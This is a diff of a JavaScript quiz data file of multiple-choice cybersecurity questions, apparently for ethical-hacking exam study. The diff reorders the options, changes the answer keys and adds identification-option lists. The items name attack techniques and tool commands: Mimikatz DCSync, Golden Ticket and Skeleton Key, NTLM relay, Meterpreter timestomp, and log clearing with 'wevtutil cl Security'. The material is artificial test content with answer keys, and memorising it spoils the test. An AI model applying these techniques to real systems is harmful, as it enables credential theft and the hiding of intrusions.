-      "Ticket Granting Ticket (TGT)",
+      "DCShadow Attack (Mimikatz lsadump::dcshadow)",
+      "Golden Ticket Attack (Mimikatz kerberos::golden)",
+      "Skeleton Key Attack (Mimikatz misc::skeleton)",
       "DCSync Attack (Mimikatz lsadump::dcsync)"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "DCSync simulates the behavior of a Domain Controller synchronizing user data with another DC using Microsoft's Directory Replication Service Remote Protocol (MS-DRSR). If an account possesses replication privileges, the attacker extracts the NTLM hash of the krbtgt account or Domain Admins without executing code on the DC itself."
+     "note": "DCSync simulates the behavior of a Domain Controller synchronizing user data with another DC using Microsoft's Directory Replication Service Remote Protocol (MS-DRSR). If an account possesses replication privileges, the attacker extracts the NTLM hash of the krbtgt account or Domain Admins without executing code on the DC itself.",
+     "id_options": [
+      "Privileged Access Management (PAM)",
+      "Discretionary Access Control (DAC)",
+      "Ticket Granting Ticket (TGT)",
+      "DCSync Attack (Mimikatz lsadump::dcsync)"
+     ]
     },
     {
      "number": 25,
@@ -32691,14 +35657,20 @@ window.DESCRIPTION_SOURCE = {
       "What graphical tool uses graph theory to visualize attack paths, access control lists (ACLs), and misconfigured trust relationships in an Active Directory domain?"
      ],
      "options": [
+      "Nessus (using credentialed domain scans)",
+      "BloodHound (ingesting data gathered by SharpHound)",
+      "PingCastle command-line report only",
+      "Responder (capturing LLMNR traffic)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "SharpHound runs on a compromised domain machine to collect ACLs, group memberships, active sessions, and local administrator rights. The JSON output is imported into BloodHound, which displays visual shortest-path graphs showing how an unprivileged user can navigate through nested groups to compromise Domain Admin.",
+     "id_options": [
       "BloodHound (ingesting data gathered by SharpHound)",
       "Security Assertion Markup Language 2.0 (SAML 2.0)",
       "OAuth 2.0 Framework (RFC 6749)",
       "AS-REP Roasting"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "SharpHound runs on a compromised domain machine to collect ACLs, group memberships, active sessions, and local administrator rights. The JSON output is imported into BloodHound, which displays visual shortest-path graphs showing how an unprivileged user can navigate through nested groups to compromise Domain Admin."
+     ]
     },
     {
      "number": 26,
@@ -32707,14 +35679,20 @@ window.DESCRIPTION_SOURCE = {
       "What XML-based open standard is widely used for enterprise Single Sign-On (SSO) to exchange authentication and authorization data between an Identity Provider (IdP) and a Service Provider (SP)?"
      ],
      "options": [
+      "Remote Authentication Dial-In User Service (RADIUS)",
+      "OAuth 2.0 Authorization Code Grant",
+      "Security Assertion Markup Language 2.0 (SAML 2.0)",
+      "Lightweight Directory Access Protocol (LDAP)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "SAML 2.0 allows enterprise users to authenticate once against a central Identity Provider (such as Okta, Ping, or Azure Entra ID) and access web-based Service Providers (such as Salesforce or AWS Console) using digitally signed XML assertion tokens, eliminating repeated password prompts.",
+     "id_options": [
       "Privileged Access Management (PAM)",
       "Security Assertion Markup Language 2.0 (SAML 2.0)",
       "FIDO2 / WebAuthn (W3C Web Authentication)",
       "Role-Based Access Control (RBAC)"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "SAML 2.0 allows enterprise users to authenticate once against a central Identity Provider (such as Okta, Ping, or Azure Entra ID) and access web-based Service Providers (such as Salesforce or AWS Console) using digitally signed XML assertion tokens, eliminating repeated password prompts."
+     ]
     },
     {
      "number": 27,
@@ -32724,13 +35702,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "OAuth 2.0 Framework (RFC 6749)",
-      "Mandatory Access Control (MAC)",
-      "ldp.exe",
-      "Discretionary Access Control (DAC)"
+      "LDAP Version 3 (RFC 4511)",
+      "Kerberos Version 5 (RFC 4120)",
+      "SAML 2.0 Assertion Framework"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "OAuth 2.0 is an authorization protocol, not an authentication protocol. It issues scoped Access Tokens (typically JSON Web Tokens / JWTs) to client applications via authorization grants, allowing a service like Spotify to access a user's Facebook friends without receiving the user's Facebook password."
+     "note": "OAuth 2.0 is an authorization protocol, not an authentication protocol. It issues scoped Access Tokens (typically JSON Web Tokens / JWTs) to client applications via authorization grants, allowing a service like Spotify to access a user's Facebook friends without receiving the user's Facebook password.",
+     "id_options": [
+      "OAuth 2.0 Framework (RFC 6749)",
+      "Mandatory Access Control (MAC)",
+      "ldp.exe",
+      "Discretionary Access Control (DAC)"
+     ]
     },
     {
      "number": 28,
@@ -32740,13 +35724,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "OpenID Connect (OIDC)",
-      "Kerberoasting",
-      "AS-REP Roasting",
-      "NTLM (NT LAN Manager / NetNTLMv2)"
+      "Lightweight Directory Access Protocol (LDAP)",
+      "System for Cross-domain Identity Management (SCIM)",
+      "Security Assertion Markup Language (SAML)"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "While OAuth 2.0 handles authorization, OIDC extends OAuth 2.0 to provide identity authentication. The authorization server returns an encrypted, signed JSON Web Token (JWT) called an id_token containing user claims (username, email, subject ID), enabling Single Sign-On."
+     "note": "While OAuth 2.0 handles authorization, OIDC extends OAuth 2.0 to provide identity authentication. The authorization server returns an encrypted, signed JSON Web Token (JWT) called an id_token containing user claims (username, email, subject ID), enabling Single Sign-On.",
+     "id_options": [
+      "OpenID Connect (OIDC)",
+      "Kerberoasting",
+      "AS-REP Roasting",
+      "NTLM (NT LAN Manager / NetNTLMv2)"
+     ]
     },
     {
      "number": 29,
@@ -32755,14 +35745,20 @@ window.DESCRIPTION_SOURCE = {
       "What passwordless authentication standard developed by the FIDO Alliance uses public-key cryptography to authenticate users via hardware security keys or platform biometrics (Windows Hello/Touch ID)?"
      ],
      "options": [
+      "SAML Web Browser SSO",
+      "FIDO2 / WebAuthn (W3C Web Authentication)",
+      "RADIUS Challenge-Response",
+      "TOTP (Time-Based One-Time Password)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "FIDO2 completely eliminates shared secrets and passwords. During registration, the device generates a public/private keypair and sends the public key to the server. During login, the server sends a challenge signed by the private key inside the hardware authenticator (YubiKey), neutralizing phishing attacks.",
+     "id_options": [
       "FIDO2 / WebAuthn (W3C Web Authentication)",
       "Security Assertion Markup Language 2.0 (SAML 2.0)",
       "ldp.exe",
       "DCSync Attack (Mimikatz lsadump::dcsync)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "FIDO2 completely eliminates shared secrets and passwords. During registration, the device generates a public/private keypair and sends the public key to the server. During login, the server sends a challenge signed by the private key inside the hardware authenticator (YubiKey), neutralizing phishing attacks."
+     ]
     },
     {
      "number": 30,
@@ -32772,13 +35768,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "The Domain Controller (running the Authentication Service and Ticket Granting Service on TCP/UDP port 88)",
-      "Prime Factorization Problem (Difficulty of factoring large prime products n = p × q)",
-      "It directly reduces the attack surface of the system by eliminating potential listening service exploits.",
-      "1) Categorize, 2) Select, 3) Implement, 4) Assess, 5) Authorize, 6) Monitor."
+      "The Global Catalog server (running LDAP queries on TCP port 3268)",
+      "The DNS Server (resolving service records on TCP/UDP port 53)",
+      "The Certificate Authority (issuing certificates on TCP port 443)"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "In Active Directory, every Domain Controller runs the KDC service. The KDC consists of two sub-services: the Authentication Service (AS), which validates initial user credentials and issues Ticket Granting Tickets (TGTs), and the Ticket Granting Service (TGS), which issues service tickets."
+     "note": "In Active Directory, every Domain Controller runs the KDC service. The KDC consists of two sub-services: the Authentication Service (AS), which validates initial user credentials and issues Ticket Granting Tickets (TGTs), and the Ticket Granting Service (TGS), which issues service tickets.",
+     "id_options": [
+      "The Domain Controller (running the Authentication Service and Ticket Granting Service on TCP/UDP port 88)",
+      "Prime Factorization Problem (Difficulty of factoring large prime products n = p × q)",
+      "It directly reduces the attack surface of the system by eliminating potential listening service exploits.",
+      "1) Categorize, 2) Select, 3) Implement, 4) Assess, 5) Authorize, 6) Monitor."
+     ]
     },
     {
      "number": 31,
@@ -32787,14 +35789,20 @@ window.DESCRIPTION_SOURCE = {
       "In the Kerberos authentication process, what ticket is returned to a user by the Authentication Service (AS) upon successful initial password verification?"
      ],
      "options": [
+      "Ticket Granting Ticket (TGT)",
+      "Session Cookie (SC)",
+      "Privilege Attribute Certificate (PAC) only",
+      "Service Ticket (ST)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "During the AS-REQ / AS-REP exchange, the user sends a timestamp encrypted with their password hash. If verified, the KDC responds with an AS-REP containing a TGT. The TGT is encrypted with the krbtgt account's secret key, which only the Domain Controller can decrypt.",
+     "id_options": [
       "AS-REP Roasting",
       "Service Principal Name (SPN)",
       "FIDO2 / WebAuthn (W3C Web Authentication)",
       "Ticket Granting Ticket (TGT)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "During the AS-REQ / AS-REP exchange, the user sends a timestamp encrypted with their password hash. If verified, the KDC responds with an AS-REP containing a TGT. The TGT is encrypted with the krbtgt account's secret key, which only the Domain Controller can decrypt."
+     ]
     },
     {
      "number": 32,
@@ -32803,14 +35811,20 @@ window.DESCRIPTION_SOURCE = {
       "What identifier in Active Directory associates a service instance (such as MSSQL or CIFS) with a specific domain service account?"
      ],
      "options": [
+      "User Principal Name (UPN)",
+      "Distinguished Name (DN)",
+      "Security Identifier (SID)",
+      "Service Principal Name (SPN)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "An SPN (e.g., MSSQLSvc/dbserver.corp.local:1433) is registered on a user or computer account in Active Directory. When a client wants to access that service, it requests a TGS ticket specifying that SPN, which is encrypted with the NTLM hash of the account associated with the SPN (the target of Kerberoasting).",
+     "id_options": [
       "FIDO2 / WebAuthn (W3C Web Authentication)",
       "Service Principal Name (SPN)",
       "Kerberoasting",
       "OAuth 2.0 Framework (RFC 6749)"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "An SPN (e.g., MSSQLSvc/dbserver.corp.local:1433) is registered on a user or computer account in Active Directory. When a client wants to access that service, it requests a TGS ticket specifying that SPN, which is encrypted with the NTLM hash of the account associated with the SPN (the target of Kerberoasting)."
+     ]
     },
     {
      "number": 33,
@@ -32819,14 +35833,20 @@ window.DESCRIPTION_SOURCE = {
       "What legacy Microsoft authentication protocol uses a three-way challenge-response handshake over port 445/139 and is vulnerable to relay attacks?"
      ],
      "options": [
+      "LDAP Simple Bind",
+      "Kerberos (Version 5)",
+      "MS-CHAPv2 over RADIUS",
+      "NTLM (NT LAN Manager / NetNTLMv2)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "While Kerberos is the default Active Directory authentication protocol, Windows falls back to NTLM when connecting via IP address or across non-trusted domains. Attackers capture NetNTLMv2 challenge-response hashes using Responder and crack them offline or relay them to unauthenticated SMB/LDAP services via ntlmrelayx.",
+     "id_options": [
       "NTLM (NT LAN Manager / NetNTLMv2)",
       "Role-Based Access Control (RBAC)",
       "Service Principal Name (SPN)",
       "Security Assertion Markup Language 2.0 (SAML 2.0)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "While Kerberos is the default Active Directory authentication protocol, Windows falls back to NTLM when connecting via IP address or across non-trusted domains. Attackers capture NetNTLMv2 challenge-response hashes using Responder and crack them offline or relay them to unauthenticated SMB/LDAP services via ntlmrelayx."
+     ]
     },
     {
      "number": 34,
@@ -32835,14 +35855,20 @@ window.DESCRIPTION_SOURCE = {
       "What access control model gives the resource owner complete discretion to grant or revoke access permissions to other users (e.g., standard Windows NTFS file permissions)?"
      ],
      "options": [
+      "Role-Based Access Control (RBAC)",
+      "Mandatory Access Control (MAC)",
+      "Attribute-Based Access Control (ABAC)",
+      "Discretionary Access Control (DAC)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Under DAC, the user who creates a file is its owner and has full authority to define who can read, write, or execute that file via Access Control Lists (ACLs). This contrasts with MAC, where security administrators define rigid system-wide rules.",
+     "id_options": [
       "Discretionary Access Control (DAC)",
       "OAuth 2.0 Framework (RFC 6749)",
       "Kerberoasting",
       "Role-Based Access Control (RBAC)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Under DAC, the user who creates a file is its owner and has full authority to define who can read, write, or execute that file via Access Control Lists (ACLs). This contrasts with MAC, where security administrators define rigid system-wide rules."
+     ]
     },
     {
      "number": 35,
@@ -32851,14 +35877,20 @@ window.DESCRIPTION_SOURCE = {
       "What military-grade access control model enforces access strictly based on security clearances assigned to users and classification labels assigned to objects?"
      ],
      "options": [
+      "Discretionary Access Control (DAC)",
+      "Rule-Based Access Control (RuBAC)",
+      "Mandatory Access Control (MAC)",
+      "Role-Based Access Control (RBAC)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "In MAC (seen in SELinux and Bell-LaPadula multilevel secure systems), access is governed by centralized security policies, not individual resource owners. Users with a 'Secret' clearance cannot read 'Top Secret' documents (No Read Up) nor write data down to an 'Unclassified' object (No Write Down).",
+     "id_options": [
       "Mandatory Access Control (MAC)",
       "DCSync Attack (Mimikatz lsadump::dcsync)",
       "Security Assertion Markup Language 2.0 (SAML 2.0)",
       "Discretionary Access Control (DAC)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "In MAC (seen in SELinux and Bell-LaPadula multilevel secure systems), access is governed by centralized security policies, not individual resource owners. Users with a 'Secret' clearance cannot read 'Top Secret' documents (No Read Up) nor write data down to an 'Unclassified' object (No Write Down)."
+     ]
     },
     {
      "number": 36,
@@ -32867,14 +35899,20 @@ window.DESCRIPTION_SOURCE = {
       "What enterprise access control model assigns permissions to specific job functions or roles rather than individual user accounts?"
      ],
      "options": [
+      "Mandatory Access Control (MAC)",
+      "Attribute-Based Access Control (ABAC)",
+      "Role-Based Access Control (RBAC)",
+      "Discretionary Access Control (DAC)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "RBAC simplifies administration by creating roles (e.g., 'Auditor', 'Database Administrator', 'Billing Specialist') and assigning appropriate permissions to each role. When employees join or leave, administrators simply assign or remove them from roles rather than managing individual ACLs.",
+     "id_options": [
       "Discretionary Access Control (DAC)",
       "Role-Based Access Control (RBAC)",
       "Attribute-Based Access Control (ABAC)",
       "DCSync Attack (Mimikatz lsadump::dcsync)"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "RBAC simplifies administration by creating roles (e.g., 'Auditor', 'Database Administrator', 'Billing Specialist') and assigning appropriate permissions to each role. When employees join or leave, administrators simply assign or remove them from roles rather than managing individual ACLs."
+     ]
     },
     {
      "number": 37,
@@ -32883,14 +35921,20 @@ window.DESCRIPTION_SOURCE = {
       "What advanced access control model evaluates contextual attributes (such as user department, current location, device compliance, and time of day) to make dynamic authorization decisions?"
      ],
      "options": [
+      "Mandatory Access Control (MAC)",
       "Role-Based Access Control (RBAC)",
-      "AS-REP Roasting",
-      "Ticket Granting Ticket (TGT)",
+      "Discretionary Access Control (DAC)",
       "Attribute-Based Access Control (ABAC)"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "ABAC (NIST SP 800-162) evaluates multiple attributes: Subject attributes (user department, clearance), Resource attributes (document classification), Action attributes (read, edit), and Environmental attributes (accessing after hours, from an unmanaged laptop), enabling fine-grained Zero Trust policies."
+     "note": "ABAC (NIST SP 800-162) evaluates multiple attributes: Subject attributes (user department, clearance), Resource attributes (document classification), Action attributes (read, edit), and Environmental attributes (accessing after hours, from an unmanaged laptop), enabling fine-grained Zero Trust policies.",
+     "id_options": [
+      "Role-Based Access Control (RBAC)",
+      "AS-REP Roasting",
+      "Ticket Granting Ticket (TGT)",
+      "Attribute-Based Access Control (ABAC)"
+     ]
     },
     {
      "number": 38,
@@ -32899,14 +35943,20 @@ window.DESCRIPTION_SOURCE = {
       "What enterprise cybersecurity solution secures, monitors, and vaults root, domain administrator, and service account credentials while providing Just-In-Time (JIT) access and session recording?"
      ],
      "options": [
+      "Password Policy Enforcement (GPO)",
+      "Identity Federation (FIM)",
+      "Single Sign-On (SSO)",
+      "Privileged Access Management (PAM)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "PAM solutions (such as Wallix, CyberArk, and BeyondTrust) isolate administrative sessions. Administrators never see the actual domain admin passwords; the PAM vault checks out a temporary credential or injects the session into an isolated proxy jump host while recording all keystrokes and video.",
+     "id_options": [
       "AS-REP Roasting",
       "FIDO2 / WebAuthn (W3C Web Authentication)",
       "Privileged Access Management (PAM)",
       "Role-Based Access Control (RBAC)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "PAM solutions (such as Wallix, CyberArk, and BeyondTrust) isolate administrative sessions. Administrators never see the actual domain admin passwords; the PAM vault checks out a temporary credential or injects the session into an isolated proxy jump host while recording all keystrokes and video."
+     ]
     },
     {
      "number": 39,
@@ -32915,14 +35965,20 @@ window.DESCRIPTION_SOURCE = {
       "Which operating system security feature randomizes the memory addresses of the program stack, heap, and libraries in RAM on every system boot to hinder buffer overflow exploits?"
      ],
      "options": [
+      "Stack Canaries",
+      "Control Flow Guard (CFG)",
+      "ASLR (Address Space Layout Randomization)",
+      "DEP (Data Execution Prevention)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "ASLR (Address Space Layout Randomization) randomizes memory space locations for key data areas to prevent attackers from predicting target EIP return addresses.",
+     "id_options": [
       "ASLR (Address Space Layout Randomization)",
       "host -t a hackeddomain.com",
       "ESP",
       "timestomp"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "ASLR (Address Space Layout Randomization) randomizes memory space locations for key data areas to prevent attackers from predicting target EIP return addresses."
+     ]
     },
     {
      "number": 40,
@@ -32931,14 +35987,20 @@ window.DESCRIPTION_SOURCE = {
       "What type of rootkit operates at Ring 0 privilege level, modifying kernel data structures and system call tables directly?"
      ],
      "options": [
+      "Hypervisor-Level Rootkit",
+      "Kernel-Mode Rootkit",
+      "Bootkit",
+      "User-Mode Rootkit"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Kernel-Mode Rootkits operate at Ring 0, hooking system calls and modifying kernel memory structures to hide processes and files.",
+     "id_options": [
       "DEP (Data Execution Prevention)",
       "Phase 3: Maintaining Access",
       "Kernel-Mode Rootkit",
       "/etc/sudoers (configured using visudo)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Kernel-Mode Rootkits operate at Ring 0, hooking system calls and modifying kernel memory structures to hide processes and files."
+     ]
     },
     {
      "number": 41,
@@ -32947,14 +36009,20 @@ window.DESCRIPTION_SOURCE = {
       "What Windows native command utility allows an administrator or attacker to clear system and security event logs via command prompt using wevtutil cl Security?"
      ],
      "options": [
+      "wevtutil",
+      "auditpol",
+      "taskkill",
+      "eventquery"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "wevtutil is the Windows Event Commandline Utility used to query and clear event logs (wevtutil cl LogName).",
+     "id_options": [
       "/var/log/auth.log (or /var/log/secure on RHEL/CentOS)",
       "Ring -1",
       "SetUID (SUID) Bit (Octal 4000 / rwsr-xr-x)",
       "wevtutil"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "wevtutil is the Windows Event Commandline Utility used to query and clear event logs (wevtutil cl LogName)."
+     ]
     },
     {
      "number": 42,
@@ -32963,14 +36031,20 @@ window.DESCRIPTION_SOURCE = {
       "What hardware/kernel security feature marks memory stack and heap regions as non-executable (NX), preventing CPU execution of shellcode injected into data buffers?"
      ],
      "options": [
+      "SEHOP (Structured Exception Handler Overwrite Protection)",
+      "UAC (User Account Control)",
+      "DEP (Data Execution Prevention)",
+      "ASLR (Address Space Layout Randomization)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "DEP (Data Execution Prevention) enforces the NX (No-Execute) bit on stack and heap memory pages to prevent execution of injected code.",
+     "id_options": [
       "timestomp",
       "Linux Capabilities",
       "DEP (Data Execution Prevention)",
       "Windows Server Update Services (WSUS)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "DEP (Data Execution Prevention) enforces the NX (No-Execute) bit on stack and heap memory pages to prevent execution of injected code."
+     ]
     },
     {
      "number": 43,
@@ -32979,14 +36053,20 @@ window.DESCRIPTION_SOURCE = {
       "What feature in Windows 10/11 uses virtualization-based security (VBS) to isolate LSASS process memory, rendering tools like Mimikatz unable to extract NTLM hashes?"
      ],
      "options": [
+      "Windows Defender SmartScreen",
+      "Windows Credential Guard",
+      "User Account Control",
+      "BitLocker Drive Encryption"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Windows Credential Guard uses Hyper-V virtualization to isolate LSASS memory in an isolated container, protecting secrets from Mimikatz.",
+     "id_options": [
       "Linux Capabilities",
       "Alternate Data Streams (ADS)",
       "Windows Credential Guard",
       "Ring -1"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Windows Credential Guard uses Hyper-V virtualization to isolate LSASS memory in an isolated container, protecting secrets from Mimikatz."
+     ]
     },
     {
      "number": 44,
@@ -32995,14 +36075,20 @@ window.DESCRIPTION_SOURCE = {
       "Which technique embeds secret malicious payload data inside innocent digital media files (such as .png images or .wav audio files) without causing visual or audible distortion?"
      ],
      "options": [
+      "File Carving",
+      "Obfuscation",
+      "Cryptography",
+      "Steganography"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Steganography conceals secret payload data inside carrier files (images, audio, video) without altering their outward appearance.",
+     "id_options": [
       "Ring -1",
       "/etc/sudoers (configured using visudo)",
       "Steganography",
       "getsystem"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Steganography conceals secret payload data inside carrier files (images, audio, video) without altering their outward appearance."
+     ]
     },
     {
      "number": 45,
@@ -33011,14 +36097,20 @@ window.DESCRIPTION_SOURCE = {
       "What CPU register points to the top of the current memory stack frame?"
      ],
      "options": [
+      "EBP",
+      "EIP",
+      "EAX",
+      "ESP"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "ESP (Extended Stack Pointer) dynamically tracks the top of the stack frame.",
+     "id_options": [
       "Security-Enhanced Linux (SELinux)",
       "ESP",
       "wevtutil",
       "Kernel-Mode Rootkit"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "ESP (Extended Stack Pointer) dynamically tracks the top of the stack frame."
+     ]
     },
     {
      "number": 46,
@@ -33027,14 +36119,20 @@ window.DESCRIPTION_SOURCE = {
       "Which tool script automatically checks a target Linux system for misconfigurations, SUID binaries, and sudo rights to find privilege escalation paths?"
      ],
      "options": [
-      "Phase 3: Maintaining Access",
-      "Security-Enhanced Linux (SELinux)",
-      "auditpol (auditpol /set /category:...)",
+      "Mimikatz",
+      "Lynis",
+      "BloodHound",
       "LinPEAS"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "LinPEAS (Linux Privilege Escalation Awesome Script) automates Linux privilege escalation enumeration."
+     "note": "LinPEAS (Linux Privilege Escalation Awesome Script) automates Linux privilege escalation enumeration.",
+     "id_options": [
+      "Phase 3: Maintaining Access",
+      "Security-Enhanced Linux (SELinux)",
+      "auditpol (auditpol /set /category:...)",
+      "LinPEAS"
+     ]
     },
     {
      "number": 47,
@@ -33043,14 +36141,20 @@ window.DESCRIPTION_SOURCE = {
       "What Windows default password hash format uses an MD4 hash of the UTF-16LE password string and is vulnerable to Pass-the-Hash attacks?"
      ],
      "options": [
+      "LM Hash",
+      "bcrypt Hash",
+      "NTLM Hash",
+      "SHA-256 Crypt Hash"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "NTLM (NT LAN Manager) stores password hashes as MD4 digests of UTF-16LE encoded passwords in the Windows SAM database and LSASS memory.",
+     "id_options": [
       "Phase 3: Maintaining Access",
       "Steganography",
       "NTLM Hash",
       "Windows Server Update Services (WSUS)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "NTLM (NT LAN Manager) stores password hashes as MD4 digests of UTF-16LE encoded passwords in the Windows SAM database and LSASS memory."
+     ]
     },
     {
      "number": 48,
@@ -33059,14 +36163,20 @@ window.DESCRIPTION_SOURCE = {
       "What persistent agent framework allows an attacker to generate executable payloads that evade traditional antivirus detection engines?"
      ],
      "options": [
+      "Nmap Scripting Engine",
+      "Wireshark Framework",
+      "Veil Framework",
+      "Aircrack-ng Suite"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "The Veil Framework generates Metasploit payloads wrapped in obfuscated code designed to bypass antivirus signatures.",
+     "id_options": [
       "timestomp",
       "Linux Capabilities",
       "Address Space Layout Randomization (ASLR)",
       "Veil Framework"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "The Veil Framework generates Metasploit payloads wrapped in obfuscated code designed to bypass antivirus signatures."
+     ]
     },
     {
      "number": 49,
@@ -33075,14 +36185,20 @@ window.DESCRIPTION_SOURCE = {
       "What phase of the System Hacking methodology involves deploying backdoors, RATs, and scheduled tasks to retain access across system reboots?"
      ],
      "options": [
+      "Phase 1: Gaining Access",
+      "Phase 2: Escalating Privileges",
+      "Phase 3: Maintaining Access",
+      "Phase 4: Clearing Logs"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Phase 3 (Maintaining Access) focuses on establishing persistent remote administrative backdoors.",
+     "id_options": [
       "Phase 3: Maintaining Access",
       "NTLM Hash",
       "Security-Enhanced Linux (SELinux)",
       "/var/log/auth.log (or /var/log/secure on RHEL/CentOS)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Phase 3 (Maintaining Access) focuses on establishing persistent remote administrative backdoors."
+     ]
     },
     {
      "number": 50,
@@ -33091,14 +36207,20 @@ window.DESCRIPTION_SOURCE = {
       "What ring architecture level represents the Hardware/Virtual Machine Monitor level for hypervisor-level rootkits?"
      ],
      "options": [
+      "Ring 0",
+      "Ring 3",
+      "Ring -1",
+      "Ring -2"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Ring -1 represents hypervisor-level virtualization hardware mode. Ring 0 is Kernel mode, and Ring 3 is User Application mode.",
+     "id_options": [
       "Phase 3: Maintaining Access",
       "timestomp",
       "Address Space Layout Randomization (ASLR)",
       "Ring -1"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Ring -1 represents hypervisor-level virtualization hardware mode. Ring 0 is Kernel mode, and Ring 3 is User Application mode."
+     ]
     },
     {
      "number": 51,
@@ -33107,14 +36229,20 @@ window.DESCRIPTION_SOURCE = {
       "What post-exploitation feature in Meterpreter modifies file MAC timestamps to defeat forensic timeline analysis?"
      ],
      "options": [
+      "hashdump",
+      "clearev",
+      "timestomp",
+      "getsystem"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "timestomp is Meterpreter's built-in anti-forensic command used to modify file modification, access, and creation timestamps.",
+     "id_options": [
       "timestomp",
       "/etc/sudoers (configured using visudo)",
       "Phase 3: Maintaining Access",
       "Linux Capabilities"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "timestomp is Meterpreter's built-in anti-forensic command used to modify file modification, access, and creation timestamps."
+     ]
     },
     {
      "number": 52,
@@ -33123,14 +36251,20 @@ window.DESCRIPTION_SOURCE = {
       "Which of the following Linux commands will resolve a domain name into IP address?"
      ],
      "options": [
+      "host -t ns hackeddomain.com",
+      "host -t soa hackeddomain.com",
+      "host -t mx hackeddomain.com",
+      "host -t a hackeddomain.com"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "host -t a hackeddomain.com: This command is used to resolve a domain name (hackeddomain.com) into its corresponding A record (IPv4 address). The -t a option specifies that you are looking for an \"A\" record, which maps a domain to an IPv4 address.",
+     "id_options": [
       "auditpol (auditpol /set /category:...)",
       "host -t a hackeddomain.com",
       "getsystem",
       "Security Account Manager (SAM) Database"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "host -t a hackeddomain.com: This command is used to resolve a domain name (hackeddomain.com) into its corresponding A record (IPv4 address). The -t a option specifies that you are looking for an \"A\" record, which maps a domain to an IPv4 address."
+     ]
     },
     {
      "number": 53,
@@ -33139,14 +36273,20 @@ window.DESCRIPTION_SOURCE = {
       "Which of the following Metasploit post-exploitation modules can be used to escalate privileges on Windows systems?"
      ],
      "options": [
+      "hashdump",
+      "getsystem",
+      "autoroute",
+      "keylogrecorder"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "The getsystem module is a built-in Metasploit module that attempts to elevate the privileges of the current user to the highest possible level, including SYSTEM-level privileges. The getuid module is used to retrieve the user ID of the current user on the target system. The keylogrecorder module is used to log keystrokes on the target system, and the autoroute module is used to add a route to the target system.",
+     "id_options": [
       "NTLM Hash",
       "ASLR (Address Space Layout Randomization)",
       "/var/log/auth.log (or /var/log/secure on RHEL/CentOS)",
       "getsystem"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "The getsystem module is a built-in Metasploit module that attempts to elevate the privileges of the current user to the highest possible level, including SYSTEM-level privileges. The getuid module is used to retrieve the user ID of the current user on the target system. The keylogrecorder module is used to log keystrokes on the target system, and the autoroute module is used to add a route to the target system."
+     ]
     },
     {
      "number": 54,
@@ -33155,14 +36295,20 @@ window.DESCRIPTION_SOURCE = {
       "In the context of Windows Security, what is a 'null' user?"
      ],
      "options": [
+      "A pseudo account that has no username and password",
+      "An account that has been suspended by the administrator",
+      "A user that has no skills",
+      "A pseudo account that was created for security testing purposes"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "A null user (also called a null session user) refers to a special kind of anonymous connection in Windows where the user connects without supplying a username or password, it can sometimes access limited system information over the network (like user lists, share names, and other data via SMB)",
+     "id_options": [
       "Data Poisoning / Training Data Poisoning (OWASP LLM03)",
       "Event ID 7045 (A service was installed in the system)",
       "It directly reduces the attack surface of the system by eliminating potential listening service exploits.",
